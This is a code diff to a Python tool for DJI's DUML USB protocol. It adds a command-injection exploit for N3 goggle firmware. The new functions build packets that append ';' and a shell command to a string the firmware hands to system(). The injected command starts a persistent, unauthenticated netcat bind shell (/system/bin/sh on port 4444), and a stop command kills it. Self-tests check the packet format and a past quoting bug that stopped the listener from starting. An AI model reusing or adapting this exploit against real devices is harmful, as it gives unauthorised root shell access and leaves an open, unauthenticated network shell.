@@ -72,8 +72,8 @@ def frame(body):
     return bytes(f)
 
 
-def make_pkt(dst, cmd_set, cmd_id, payload, ack, seq):
-    body = bytes([HOST, dst, seq & 0xFF, (seq >> 8) & 0xFF, ack, cmd_set, cmd_id]) + bytes(payload)
+def make_pkt(dst, cmd_set, cmd_id, payload, ack, seq, sender=HOST):
+    body = bytes([sender, dst, seq & 0xFF, (seq >> 8) & 0xFF, ack, cmd_set, cmd_id]) + bytes(payload)
     return frame(body)
 
 
@@ -142,6 +142,88 @@ def enable_plan():
     )
 
 
+# --- N3 (zv300) blackbox command channel --------------------------------------
+# Readable reference only (E420Z/DJI-GOGGLE-N3-ADB-ROOT-SHELL-APP, tested on a real
+# N3 fw 0900): N3 firmware answers cmd_set 0x19 / cmd_id 0x31 on the same bulk
+# endpoints with a handler that takes a shell string out of the payload. The handler
+# runs "busybox df | grep <string>" through system(), so the string is appended after
+# the "foo" dedup prefix with a plain ";" and NO quote: an unclosed quote is a shell
+# syntax error and the listener never starts (that was the v1.6.6-n3-test-1 failure).
+# Replies carry the same cmd_set / cmd_id. Command length travels in one byte.
+N3_DST = 0x5D
+N3_CMD_SET = 0x19
+N3_CMD_ID = 0x31
+N3_ACK = 0x40
+N3_SEQ = 0x9000
+N3_SENDER = 0x0A          # the blackbox command channel sends from 0x0A (E420Z reference)
+N3_PREFIX = 'foo'
+N3_SHELL_HOST = '192.168.60.2'
+N3_SHELL_PORT = 4444
+
+# nc is looked up in the known busybox/toybox locations; the while-loop re-arms, so a
+# session survives one dropped client. STOP kills any "nc -l" listener and its wrapper.
+N3_STOP_CMD = "%s;pkill -f 'nc -l'" % N3_PREFIX
+N3_SHELL_CMD = ("%s;(while true; do for b in /system/xbin/busybox /system/bin/busybox "
+                "/system/bin/toybox; do [ -x $b ] && $b nc -l -p %d -e /system/bin/sh "
+                "2>/dev/null && break; done; done &)" % (N3_PREFIX, N3_SHELL_PORT))
+
+
+def n3_cmd_pkt(cmd, seq=N3_SEQ):
+    """Blackbox command frame: 01 02 00 <len> <command bytes> 00 inside a DUML frame."""
+    b = cmd.encode() if isinstance(cmd, str) else bytes(cmd)
+    if not b:
+        raise ValueError('empty command')
+    if len(b) > 0xFF:
+        raise ValueError('command too long for one length byte: %d' % len(b))
+    payload = bytes([1, 2, 0, len(b)]) + b + b'\x00'
+    return make_pkt(N3_DST, N3_CMD_SET, N3_CMD_ID, payload, N3_ACK, seq, sender=N3_SENDER)
+
+
+def n3_reply_payload(pkt):
+    """Payload of a blackbox answer frame, or None for any other frame."""
+    if pkt_kind(pkt) != (N3_CMD_SET, N3_CMD_ID) or len(pkt) < 13:
+        return None
+    return pkt[11:-2]
+
+
+def iter_frames(blob):
+    """Yield (ack, cmd_set, cmd_id, payload) for each well-formed DUML frame in blob.
+
+    blob is raw USB read data that may hold several frames back to back; frames are
+    0x55 | len(11 bits) | ver | crc8 | body | crc16, so the body starts at offset 4.
+    """
+    i = 0
+    while i + 4 <= len(blob):
+        if blob[i] != 0x55:
+            i += 1
+            continue
+        length = blob[i + 1] | ((blob[i + 2] & 0x03) << 8)
+        if length < 6:
+            i += 1
+            continue
+        if i + length > len(blob):
+            break
+        body = blob[i + 4:i + length - 2]
+        if len(body) >= 7:
+            yield (body[4], body[5], body[6], bytes(body[7:]))
+        i += length
+
+
+def describe_n3_replies(blob):
+    """One-line summary of the blackbox replies in raw USB data, for the log.
+
+    Shows the ack byte and the reply payload hex so a failure is self-diagnosing:
+    the handler answers 00 when system() returned 0 (the command ran), e8 when the
+    "busybox df | grep" probe found no usable SD (the shell still ran), e0 when the
+    (cmd_set, cmd_id) has no handler. Anything else is a firmware-level error.
+    """
+    out = []
+    for ack, cmd_set, cmd_id, payload in iter_frames(blob):
+        if (cmd_set, cmd_id) == (N3_CMD_SET, N3_CMD_ID):
+            out.append('ack=%02x body=%s' % (ack, payload[:32].hex() or '(empty)'))
+    return '; '.join(out)
+
+
 def reassemble(blob):
     """Concatenate DUML frame payloads, dropping 0x55 header + crc16."""
     out = bytearray()
@@ -205,4 +287,23 @@ if __name__ == '__main__':
     assert {pkt_kind(x) for x in p['handshake']} == HANDSHAKE_KINDS
     assert pkt_kind(identity_pkt()) == IDENTITY_KIND and identity_pkt()[5] == 0x3C
     assert len(dev_scan_candidates()) == 15 and all(pkt_kind(x)[0] == CMDSET_WMS for x in dev_scan_candidates())
+    shell = n3_cmd_pkt(N3_SHELL_CMD)
+    stop = n3_cmd_pkt(N3_STOP_CMD, N3_SEQ + 1)
+    assert len(N3_SHELL_CMD.encode()) <= 0xFF and len(N3_STOP_CMD.encode()) <= 0xFF
+    for pkt in (shell, stop):
+        assert pkt[0] == 0x55 and pkt[4] == N3_SENDER and pkt[5] == N3_DST and pkt[8] == N3_ACK
+        assert pkt_kind(pkt) == (N3_CMD_SET, N3_CMD_ID)
+        assert n3_reply_payload(pkt) == pkt[11:-2] == reassemble(pkt)[7:]
+    assert shell[11:14] == bytes([1, 2, 0]) and shell[14] == len(N3_SHELL_CMD.encode())
+    assert shell[15:18] == b'foo' and shell[-3] == 0
+    # the v1.6.6-n3-test-1 regression: a stray quote after the prefix is a shell
+    # syntax error, so the listener never started. The prefix must be a bare "foo;".
+    assert N3_SHELL_CMD.startswith('foo;') and "foo';" not in N3_SHELL_CMD
+    assert N3_STOP_CMD.startswith('foo;') and "foo';" not in N3_STOP_CMD
+    frames = list(iter_frames(shell))
+    assert frames and frames[0][:3] == (N3_ACK, N3_CMD_SET, N3_CMD_ID)
+    assert describe_n3_replies(shell).startswith('ack=40 body=')
+    assert n3_reply_payload(adb_enable_pkt()) is None
     print('duml self-check OK; enable packet', ref)
+    print('n3 blackbox shell packet', shell.hex())
+    print('n3 blackbox stop packet ', stop.hex())
